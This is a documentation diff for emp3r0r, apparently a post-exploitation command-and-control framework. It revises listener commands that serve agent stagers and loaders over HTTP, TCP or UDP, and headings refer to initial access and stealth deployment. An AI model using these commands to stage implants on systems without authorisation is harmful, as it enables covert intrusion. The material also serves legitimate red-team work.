@@ -80,13 +80,13 @@ The standalone listener is a separate binary that can be deployed on any system:
 
 ```bash
 # HTTP listener (recommended for initial access)
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 
 # TCP listener (faster, less stealthy)
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type tcp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type tcp
 
 # UDP listener
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type udp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type udp
 ```
 
 Or compile manually:
@@ -94,7 +94,7 @@ Or compile manually:
 ```bash
 cd core/cmd/listener
 go build -o listener
-./listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+./listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 #### Agent-Side Listener Module
@@ -119,7 +119,7 @@ From the emp3r0r console, run the module directly by its literal name:
 target <agent_id>
 
 # Run listener module directly
-listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 ## 4. Recommended Stealth Deployment: shellcode_stager
@@ -189,7 +189,7 @@ After selecting an agent, you can use modules directly by their literal names.
 ls_modules
 
 # Run a module directly
-listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 - **In-Memory Helpers**:
